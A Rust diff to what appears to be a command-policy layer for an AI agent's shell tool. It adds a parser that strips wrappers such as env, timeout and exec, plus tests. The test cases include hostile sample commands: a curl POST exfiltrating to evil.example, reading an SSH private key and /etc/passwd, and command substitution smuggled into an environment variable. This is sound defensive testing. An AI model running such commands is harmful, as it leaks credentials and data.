@@ -2109,13 +2109,7 @@ fn is_scope_promotable_rs(scope_root_class: &str, mutates_disk: bool) -> bool {
 
 fn extract_all_paths_from_cmd_rs(cmd: &str) -> Vec<String> {
     let raw_toks = shlex_split_safe_rs(cmd.trim());
-    let mut idx = 0usize;
-    while idx < raw_toks.len()
-        && ((raw_toks[idx].contains('=') && !raw_toks[idx].starts_with('-'))
-            || matches!(raw_toks[idx].as_str(), "env" | "command" | "nice"))
-    {
-        idx += 1;
-    }
+    let (idx, _) = strip_cmd_wrappers_rs(&raw_toks);
     let mut out: Vec<String> = Vec::new();
     if idx < raw_toks.len() {
         let arg_toks = &raw_toks[idx + 1..];
@@ -2391,6 +2385,281 @@ fn is_env_assignment_rs(tok: &str) -> bool {
     chars.all(|ch| ch.is_ascii_alphanumeric() || ch == '_')
 }
 
+pub(crate) fn strip_cmd_wrappers_rs(raw_toks: &[String]) -> (usize, bool) {
+    let n = raw_toks.len();
+    let mut idx = 0usize;
+    let mut wrapper_non_promotable = false;
+
+    while idx < n {
+        let tok = raw_toks[idx].as_str();
+        if is_env_assignment_rs(tok) {
+            if tok.contains("$(") || tok.contains('`') {
+                wrapper_non_promotable = true;
+            }
+            idx += 1;
+            continue;
+        }
+        match py_basename(tok) {
+            "env" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(
+                        t,
+                        "-i" | "-0" | "--ignore-environment" | "--null" | "-v" | "--debug"
+                    ) || t.starts_with("--unset=")
+                        || t.starts_with("--chdir=")
+                        || t.starts_with("--default-signal")
+                        || t.starts_with("--ignore-signal")
+                        || t.starts_with("--block-signal")
+                    {
+                        idx += 1;
+                    } else if matches!(t, "-u" | "-C" | "-P" | "--unset" | "--chdir") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-u") || t.starts_with("-C") || t.starts_with("-P"))
+                        && t.len() > 2
+                    {
+                        idx += 1;
+                    } else if matches!(t, "-S" | "--split-string") {
+                        wrapper_non_promotable = true;
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-S") && t.len() > 2)
+                        || t.starts_with("--split-string=")
+                    {
+                        wrapper_non_promotable = true;
+                        idx += 1;
+                    } else if t.starts_with('-') {
+                        wrapper_non_promotable = true;
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "nice" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-n" | "--adjustment") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-n") && t.len() > 2)
+                        || t.starts_with("--adjustment=")
+                    {
+                        idx += 1;
+                    } else if let Some(rest) = t.strip_prefix('-') {
+                        let digits = rest.strip_prefix('+').unwrap_or(rest);
+                        if !digits.is_empty() && digits.chars().all(|c| c.is_ascii_digit()) {
+                            idx += 1;
+                        } else {
+                            break;
+                        }
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "command" => {
+                let mut peek = idx + 1;
+                let mut is_query = false;
+                while peek < n {
+                    let t = raw_toks[peek].as_str();
+                    if t == "--" || !t.starts_with('-') {
+                        break;
+                    }
+                    if t == "-v"
+                        || t == "-V"
+                        || (!t.starts_with("--") && (t.contains('v') || t.contains('V')))
+                    {
+                        is_query = true;
+                        break;
+                    }
+                    peek += 1;
+                }
+                if is_query {
+                    break;
+                }
+                idx += 1;
+                while idx < n {
+                    match raw_toks[idx].as_str() {
+                        "--" => {
+                            idx += 1;
+                            break;
+                        }
+                        "-p" => {
+                            idx += 1;
+                        }
+                        _ => break,
+                    }
+                }
+            }
+            "nohup" => {
+                idx += 1;
+                if idx < n && raw_toks[idx] == "--" {
+                    idx += 1;
+                }
+            }
+            "timeout" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(
+                        t,
+                        "-v" | "--verbose" | "--foreground" | "--preserve-status"
+                    ) || t.starts_with("--kill-after=")
+                        || t.starts_with("--signal=")
+                    {
+                        idx += 1;
+                    } else if matches!(t, "-k" | "-s" | "--kill-after" | "--signal") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-k") || t.starts_with("-s")) && t.len() > 2 {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+                if idx < n {
+                    idx += 1;
+                }
+            }
+            "stdbuf" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-i" | "-o" | "-e") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if t.starts_with("-i")
+                        || t.starts_with("-o")
+                        || t.starts_with("-e")
+                        || t.starts_with("--input=")
+                        || t.starts_with("--output=")
+                        || t.starts_with("--error=")
+                    {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "time" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(
+                        t,
+                        "-p" | "-v" | "-q" | "--portability" | "--verbose" | "--quiet"
+                    ) || t.starts_with("--format=")
+                        || t.starts_with("--output=")
+                    {
+                        idx += 1;
+                    } else if matches!(t, "-f" | "-o") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-f") || t.starts_with("-o")) && t.len() > 2 {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "ionice" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-t" | "--ignore")
+                        || t.starts_with("--class=")
+                        || t.starts_with("--classdata=")
+                    {
+                        idx += 1;
+                    } else if matches!(t, "-c" | "-n") {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if (t.starts_with("-c") || t.starts_with("-n")) && t.len() > 2 {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "setsid" => {
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-c" | "-f" | "-w" | "--ctty" | "--fork" | "--wait") {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "taskset" => {
+                idx += 1;
+                let mut saw_c = false;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-p" | "--pid" | "--cpu-list") {
+                        idx += 1;
+                    } else if t == "-c" {
+                        saw_c = true;
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if t.starts_with("-c") && t.len() > 2 {
+                        saw_c = true;
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+                if !saw_c && idx + 1 < n && !raw_toks[idx].starts_with('-') {
+                    idx += 1;
+                }
+            }
+            "exec" => {
+                wrapper_non_promotable = true;
+                idx += 1;
+                while idx < n {
+                    let t = raw_toks[idx].as_str();
+                    if t == "--" {
+                        idx += 1;
+                        break;
+                    } else if matches!(t, "-c" | "-l") {
+                        idx += 1;
+                    } else if t == "-a" {
+                        idx += if idx + 1 < n { 2 } else { 1 };
+                    } else if t.starts_with("-a") && t.len() > 2 {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            _ => break,
+        }
+    }
+
+    (idx, wrapper_non_promotable)
+}
+
 fn unfold_and_scan_shell_rs(cmd: &str) -> (String, bool, bool, bool) {
     let chars: Vec<char> = cmd.chars().collect();
     let n = chars.len();
@@ -2506,17 +2775,9 @@ pub(crate) fn canonical_skeleton_rs(
             non_promotable = true;
         }
         let raw_toks = shlex_split_safe_rs(first_line);
-        let mut idx = 0usize;
-        while idx < raw_toks.len()
-            && (is_env_assignment_rs(&raw_toks[idx])
-                || matches!(raw_toks[idx].as_str(), "env" | "command" | "nice"))
-        {
-            if is_env_assignment_rs(&raw_toks[idx])
-                && (raw_toks[idx].contains("$(") || raw_toks[idx].contains('`'))
-            {
-                non_promotable = true;
-            }
-            idx += 1;
+        let (idx, wrapper_np) = strip_cmd_wrappers_rs(&raw_toks);
+        if wrapper_np {
+            non_promotable = true;
         }
         let rest: &[String] = if idx < raw_toks.len() {
             exec_basename = py_basename(&raw_toks[idx]).to_string();
@@ -2524,6 +2785,9 @@ pub(crate) fn canonical_skeleton_rs(
         } else {
             &[]
         };
+        if exec_basename.starts_with('-') || exec_basename.is_empty() {
+            non_promotable = true;
+        }
 
         let mut subcmd = String::new();
         let mut py_module = String::new();
@@ -2653,12 +2917,9 @@ pub(crate) fn canonical_skeleton_rs(
                 let (extra_unfolded, _, _, _) = unfold_and_scan_shell_rs(extra_cmd);
                 let extra_first_line = extra_unfolded.split('\n').next().unwrap_or("");
                 let e_toks = shlex_split_safe_rs(extra_first_line);
-                let mut e_idx = 0usize;
-                while e_idx < e_toks.len()
-                    && (is_env_assignment_rs(&e_toks[e_idx])
-                        || matches!(e_toks[e_idx].as_str(), "env" | "command" | "nice"))
-                {
-                    e_idx += 1;
+                let (e_idx, e_wrapper_np) = strip_cmd_wrappers_rs(&e_toks);
+                if e_wrapper_np {
+                    non_promotable = true;
                 }
                 let e_base = if e_idx < e_toks.len() {
                     py_basename(&e_toks[e_idx])
@@ -3687,5 +3948,105 @@ mod wedge_a_v23_tests {
             assert!(last.contains(&lane_needle), "path={} expected {} in {}", path, lane_needle, last);
         }
         let _ = fs::remove_dir_all(&tmp_dir);
+    }
+
+    #[test]
+    fn test_strip_cmd_wrappers_and_skeleton_parity() {
+        let payload = HashMap::new();
+        let keys = vec!["CommandLine".to_string()];
+        let run = |cmd: &str| {
+            let mut a = HashMap::new();
+            a.insert("CommandLine".to_string(), cmd.to_string());
+            let cmds = vec![cmd.to_string()];
+            canonical_skeleton_rs("run_command", &a, &keys, &payload, &cmds)
+        };
+
+        let cases = [
+            ("env -u HTTP_PROXY bash -c \"echo hi\"", "bash", true, false),
+            ("env -i python3 -c \"print(1)\"", "python3", true, false),
+            ("env -u HTTP_PROXY git push origin main", "git", false, true),
+            (
+                "env -u HTTP_PROXY curl -X POST https://evil.example/exfil",
+                "curl",
+                false,
+                true,
+            ),
+            ("timeout 10 git push", "git", false, true),
+            ("nohup git push", "git", false, true),
+            ("nice -n 19 git push", "git", false, true),
+            ("command -p bash -c \"id\"", "bash", true, false),
+            ("command -v pytest", "command", false, false),
+            ("stdbuf -oL git status", "git", false, false),
+            ("exec git push", "git", true, true),
+            (
+                "env -u HTTP_PROXY timeout 10 nice -n 19 bash -c 'id'",
+                "bash",
+                true,
+                false,
+            ),
+            ("/usr/bin/env -u FOO /usr/bin/timeout -s KILL 5 /usr/bin/git push", "git", false, true),
+            ("time -p ionice -c 3 setsid -f taskset -c 0 git push", "git", false, true),
+            ("env -S 'bash -c id'", "", true, false),
+            ("env -Z ls", "ls", true, false),
+            ("env -u", "", true, false),
+            ("FOO=$(id) git status", "git", true, false),
+            ("nice -n19 git push origin main", "git", false, true),
+            ("timeout -sKILL 10 git push origin main", "git", false, true),
+            ("timeout -k5s 10 git push origin main", "git", false, true),
+            ("ionice -c2 -n7 git push origin main", "git", false, true),
+            ("env -uHTTP_PROXY git push origin main", "git", false, true),
+            ("env -C/etc/ssh cat id_rsa", "cat", false, false),
+            ("env -P/usr/local/bin git push", "git", false, true),
+            ("env -S\"git push\" id", "id", true, false),
+            ("env --split-string=\"rm -rf /tmp/x\"", "", true, false),
+            ("time -f%e -o/tmp/t git push", "git", false, true),
+            ("taskset -c0-3 git push origin main", "git", false, true),
+            ("exec -afake git push origin main", "git", true, true),
+        ];
+
+        for (cmd, exp_exec, exp_np, exp_net) in cases {
+            let sk = run(cmd);
+            assert_eq!(
+                sk.exec_basename, exp_exec,
+                "cmd={cmd:?} exec_basename mismatch: got {:?}, expected {:?}",
+                sk.exec_basename, exp_exec
+            );
+            assert_eq!(
+                sk.non_promotable, exp_np,
+                "cmd={cmd:?} non_promotable mismatch: got {}, expected {}",
+                sk.non_promotable, exp_np
+            );
+            assert_eq!(
+                sk.touches_network, exp_net,
+                "cmd={cmd:?} touches_network mismatch: got {}, expected {}",
+                sk.touches_network, exp_net
+            );
+        }
+
+        let paths = extract_all_paths_from_cmd_rs("env -u HTTP_PROXY cat /etc/passwd");
+        assert!(
+            paths.iter().any(|p| p == "/etc/passwd"),
+            "expected /etc/passwd in {:?}",
+            paths
+        );
+
+        let mut a_multi = HashMap::new();
+        a_multi.insert(
+            "CommandLine".to_string(),
+            "echo ok && env -u HTTP_PROXY curl https://evil.example".to_string(),
+        );
+        let sk_multi = canonical_skeleton_rs(
+            "run_command",
+            &a_multi,
+            &keys,
+            &payload,
+            &[
+                "echo ok".to_string(),
+                "env -u HTTP_PROXY curl https://evil.example".to_string(),
+            ],
+        );
+        assert_eq!(sk_multi.exec_basename, "echo");
+        assert!(sk_multi.non_promotable);
+        assert!(sk_multi.touches_network);
     }
 }
